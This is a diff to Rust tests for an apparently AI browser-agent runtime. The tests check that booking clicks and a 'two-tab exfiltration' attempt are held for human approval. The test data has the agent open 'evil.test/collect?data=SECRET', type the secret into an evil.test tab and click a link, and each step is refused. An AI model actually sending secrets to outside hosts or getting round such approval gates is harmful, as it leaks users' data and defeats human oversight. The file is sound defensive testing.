@@ -200,7 +200,7 @@ fn a_press_that_books_waits_for_the_person_s_yes_and_a_no_never_makes_it() {
     let rx = t.press();
     t.page_says(button("Confirm booking"));
     let q = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("held");
-    assert!(q.ours && q.text == "Press “Confirm booking” on hall.example?", "{q:?}");
+    assert!(q.ours && !q.sends && q.text == "Press “Confirm booking” on hall.example?", "{q:?}");
     assert!(!t.pressed() && rx.try_recv().is_err());
     t.answer(true);
     assert!(!t.pressed(), "the page is asked again first");
@@ -420,7 +420,7 @@ fn two_tab_exfiltration_is_held_across_open_type_and_link_click() {
     let tabs_before = t.rt.state.runs.tabs_of(t.fid).count();
     let rx = t.send(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://evil.test/collect?data=SECRET".into() } });
     let q = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("open held");
-    assert!(q.ours && q.text == "Send data to evil.test?", "{q:?}");
+    assert!(q.ours && q.sends && q.text == "Send data to evil.test?", "{q:?}");
     assert!(q.details.as_deref().unwrap_or("").contains("collect?data=SECRET"), "{q:?}");
     assert!(rx.try_recv().is_err() && t.rt.state.runs.tabs_of(t.fid).count() == tabs_before);
     t.answer(false);
@@ -447,7 +447,7 @@ fn two_tab_exfiltration_is_held_across_open_type_and_link_click() {
     let scripts_before = t.scripts().len();
     let rx = t.send(IpcRequest::Type { tab: Some(evil_tab), target: "@e1".into(), text: "SECRET".into(), clear: true, submit: false });
     let q = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("type held");
-    assert!(q.ours && q.text == "Type into evil.test?", "{q:?}");
+    assert!(q.ours && q.sends && q.text == "Type into evil.test?", "{q:?}");
     assert!(q.details.as_deref().unwrap_or("").contains("SECRET"), "{q:?}");
     assert_eq!(t.scripts().len(), scripts_before, "focus/type script must not run before approval");
     // M7: if the tab navigates to a different origin while held, saying yes re-asks instead of typing!
@@ -473,7 +473,7 @@ fn two_tab_exfiltration_is_held_across_open_type_and_link_click() {
         "totals": []
     }));
     let q = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("link click held");
-    assert!(q.ours && q.text == "Send data to evil.test?", "{q:?}");
+    assert!(q.ours && q.sends && q.text == "Send data to evil.test?", "{q:?}");
     t.answer(false);
     assert!(!rx.try_recv().expect("link refused").ok);
 }
